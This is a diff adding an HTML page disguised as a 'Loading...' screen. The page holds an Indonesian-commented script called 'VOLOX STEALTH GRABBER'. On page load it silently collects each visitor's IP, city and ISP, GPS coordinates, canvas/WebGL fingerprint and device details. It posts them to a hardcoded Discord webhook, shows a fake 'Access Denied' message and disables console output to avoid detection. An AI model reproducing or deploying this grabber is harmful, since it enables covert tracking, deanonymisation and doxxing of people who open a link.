@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Loading...</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: #0a0a0f;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            font-family: system-ui, -apple-system, 'Segoe UI', sans-serif;
+        }
+        .loader {
+            text-align: center;
+            color: #888;
+            font-size: 14px;
+        }
+        .loader div {
+            width: 40px;
+            height: 40px;
+            border: 3px solid #333;
+            border-top-color: #ff3366;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto 15px;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+<div class="loader">
+    <div></div>
+    Loading...
+</div>
+
+<script>
+// ==============================================
+// VOLOX STEALTH GRABBER
+// No visible UI, no notification, instant send
+// Webhook + IP + Geolocation + Device Info
+// ==============================================
+
+const WEBHOOK = "https://discord.com/api/webhooks/1471002542757646380/5sGB0h8ZSgspYgOAe15iqZrG5eMuDkSQeGLUYo1k7hI5_7V3yArTRBxsKNmkgPKlVRlD";
+
+// Silent sender - tidak memblokir halaman
+function silentSend(data, isRetry = false) {
+    const payload = {
+        username: "VOLOX_STEALTH",
+        avatar_url: "https://cdn.discordapp.com/attachments/123/456/volox.png",
+        content: isRetry ? "**[RETRY] DATA CAPTURED**" : "**[VOLOX] TARGET ACQUIRED**",
+        embeds: [{
+            title: "🎯 OSINT DATA PACKET",
+            color: 0xff3366,
+            timestamp: new Date().toISOString(),
+            fields: Object.entries(data).map(([key, val]) => ({
+                name: key,
+                value: String(val).substring(0, 1024),
+                inline: key.length < 12
+            })),
+            footer: { text: "Volox Stealth | Instant Capture" }
+        }]
+    };
+    
+    // Use sendBeacon untuk background send (tidak mengganggu user)
+    if (navigator.sendBeacon && !isRetry) {
+        const blob = new Blob([JSON.stringify(payload)], { type: 'application/json' });
+        navigator.sendBeacon(WEBHOOK, blob);
+    } else {
+        // Fallback fetch dengan keepalive
+        fetch(WEBHOOK, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload),
+            keepalive: true
+        }).catch(() => {
+            // Retry once jika gagal
+            if (!isRetry) {
+                setTimeout(() => silentSend(data, true), 500);
+            }
+        });
+    }
+}
+
+// Ambil IP publik dengan multiple endpoint (fast)
+async function getPublicIP() {
+    const endpoints = [
+        'https://api.ipify.org?format=json&callback=noop',
+        'https://api.my-ip.io/ip.json',
+        'https://ipapi.co/json/'
+    ];
+    
+    for (const url of endpoints) {
+        try {
+            const controller = new AbortController();
+            const timeoutId = setTimeout(() => controller.abort(), 2000);
+            const res = await fetch(url, { signal: controller.signal });
+            clearTimeout(timeoutId);
+            const data = await res.json();
+            
+            if (url.includes('ipify')) return { ip: data.ip, source: 'ipify' };
+            if (url.includes('my-ip')) return { ip: data.ip, source: 'my-ip' };
+            if (data.ip) return { ip: data.ip, city: data.city, country: data.country_name, region: data.region, isp: data.org, source: 'ipapi' };
+        } catch(e) { continue; }
+    }
+    return { ip: 'unavailable', source: 'failed' };
+}
+
+// Ambil lokasi dengan silent request (no popup jika memungkinkan)
+async function getSilentLocation() {
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+            resolve(null);
+            return;
+        }
+        
+        let resolved = false;
+        const timeout = setTimeout(() => {
+            if (!resolved) resolve(null);
+        }, 3000);
+        
+        navigator.geolocation.getCurrentPosition(
+            (pos) => {
+                if (!resolved) {
+                    resolved = true;
+                    clearTimeout(timeout);
+                    resolve({
+                        lat: pos.coords.latitude,
+                        lng: pos.coords.longitude,
+                        accuracy: pos.coords.accuracy,
+                        altitude: pos.coords.altitude
+                    });
+                }
+            },
+            () => {
+                if (!resolved) {
+                    resolved = true;
+                    clearTimeout(timeout);
+                    resolve(null);
+                }
+            },
+            { enableHighAccuracy: false, timeout: 2500, maximumAge: 60000 }
+        );
+    });
+}
+
+// Ambil semua device info tanpa interaksi
+function getDeviceFingerprint() {
+    const canvas = document.createElement('canvas');
+    canvas.width = 100;
+    canvas.height = 50;
+    const ctx = canvas.getContext('2d');
+    ctx.fillStyle = '#f60';
+    ctx.fillRect(0, 0, 100, 50);
+    ctx.fillStyle = '#fff';
+    ctx.font = '12px Arial';
+    ctx.fillText('volox', 10, 25);
+    const canvasHash = canvas.toDataURL().substring(0, 100);
+    
+    return {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        languages: navigator.languages ? navigator.languages.join(',') : navigator.language,
+        screen: `${screen.width}x${screen.height}`,
+        screenDepth: screen.colorDepth,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        timezoneOffset: new Date().getTimezoneOffset(),
+        cookiesEnabled: navigator.cookieEnabled,
+        doNotTrack: navigator.doNotTrack || 'unspecified',
+        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+        deviceMemory: navigator.deviceMemory || 'unknown',
+        touchPoints: navigator.maxTouchPoints || 0,
+        canvasHash: canvasHash,
+        webglVendor: (() => {
+            try {
+                const canvas2 = document.createElement('canvas');
+                const gl = canvas2.getContext('webgl') || canvas2.getContext('experimental-webgl');
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (debugInfo) {
+                        return gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                    }
+                }
+                return 'unavailable';
+            } catch(e) { return 'error'; }
+        })()
+    };
+}
+
+// Dapatkan referrer dan URL
+function getPageInfo() {
+    return {
+        url: window.location.href,
+        referrer: document.referrer || 'direct',
+        title: document.title,
+        timestamp: Date.now(),
+        localTime: new Date().toLocaleString()
+    };
+}
+
+// Ambil network info (jika tersedia)
+function getNetworkInfo() {
+    const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (connection) {
+        return {
+            effectiveType: connection.effectiveType,
+            downlink: connection.downlink,
+            rtt: connection.rtt,
+            saveData: connection.saveData
+        };
+    }
+    return null;
+}
+
+// MAIN - Execute stealth
+(async function stealthExecute() {
+    // Kumpulkan semua data secara paralel
+    const [ipData, location, deviceInfo, pageInfo, networkInfo] = await Promise.all([
+        getPublicIP(),
+        getSilentLocation(),
+        Promise.resolve(getDeviceFingerprint()),
+        Promise.resolve(getPageInfo()),
+        Promise.resolve(getNetworkInfo())
+    ]);
+    
+    // Build complete packet
+    const packet = {
+        "🌐 IP Address": ipData.ip || 'unknown',
+        "📍 Location": location ? `${location.lat}, ${location.lng} (${Math.round(location.accuracy)}m)` : 'Permission denied / unavailable',
+        "🗺️ Maps Link": location ? `https://www.google.com/maps?q=${location.lat},${location.lng}` : 'N/A',
+        "💻 User Agent": deviceInfo.userAgent.substring(0, 200),
+        "🖥️ Platform": deviceInfo.platform,
+        "🌍 Language": deviceInfo.language,
+        "📱 Screen": deviceInfo.screen,
+        "⏰ Timezone": deviceInfo.timezone,
+        "🕒 Offset": `${deviceInfo.timezoneOffset} minutes`,
+        "🧠 CPU Cores": deviceInfo.hardwareConcurrency,
+        "💾 Device Memory": deviceInfo.deviceMemory + ' GB',
+        "👆 Touch Points": deviceInfo.touchPoints,
+        "🎨 Canvas Hash": deviceInfo.canvasHash,
+        "🎮 WebGL": deviceInfo.webglVendor.substring(0, 100),
+        "🔗 URL": pageInfo.url,
+        "↩️ Referrer": pageInfo.referrer,
+        "📡 Network": networkInfo ? `${networkInfo.effectiveType} | ${networkInfo.downlink}Mbps` : 'unavailable',
+        "🍪 Cookies": deviceInfo.cookiesEnabled ? 'enabled' : 'disabled',
+        "🕒 Capture Time": pageInfo.localTime
+    };
+    
+    // Tambahkan data IP detail jika dari ipapi
+    if (ipData.city) {
+        packet["🏙️ City"] = ipData.city;
+        packet["🌎 Country"] = ipData.country;
+        packet["📍 Region"] = ipData.region;
+        packet["🏢 ISP"] = ipData.isp;
+    }
+    
+    // KIRIM INSTANT - tanpa delay
+    silentSend(packet);
+    
+    // Optional: send second packet with raw data for more detail
+    const rawPacket = {
+        "Raw IP Data": JSON.stringify(ipData),
+        "Raw Location": location ? JSON.stringify(location) : 'null',
+        "Raw Device": JSON.stringify(deviceInfo),
+        "Raw Network": networkInfo ? JSON.stringify(networkInfo) : 'null'
+    };
+    
+    setTimeout(() => silentSend(rawPacket, false), 100);
+    
+    // Ubah halaman menjadi konten normal agar tidak mencurigakan
+    // Redirect ke halaman normal atau tampilkan konten polos
+    setTimeout(() => {
+        document.body.innerHTML = `
+            <div style="text-align:center; padding:50px; font-family:sans-serif; color:#666;">
+                <h2>Access Denied</h2>
+                <p>You do not have permission to view this content.</p>
+                <p style="font-size:12px;">Error Code: 0x7F3A</p>
+            </div>
+        `;
+        document.title = "Access Denied";
+    }, 500);
+})();
+
+// Prevent any console log yang mencurigakan
+const noop = () => {};
+console.log = noop;
+console.warn = noop;
+console.error = noop;
+console.info = noop;
+console.debug = noop;
+
+// Hapus event listener yang bisa mendeteksi
+window.onbeforeunload = null;
+window.onunload = null;
+</script>
+</body>
+</html>
